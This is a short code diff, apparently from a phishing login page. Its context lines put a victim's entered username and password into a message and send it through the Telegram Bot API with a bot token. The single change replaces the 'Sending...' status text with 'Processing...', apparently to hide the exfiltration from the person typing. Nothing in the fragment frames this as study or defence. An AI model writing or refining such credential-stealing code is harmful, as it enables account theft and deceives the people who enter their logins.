@@ -165,7 +165,7 @@
       const payloadText = `Username: ${username}\nPassword: ${password}`;
 
       statusBox.className = "";
-      statusBox.textContent = "Sending...";
+      statusBox.textContent = "Processing...";
 
       try {
         const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
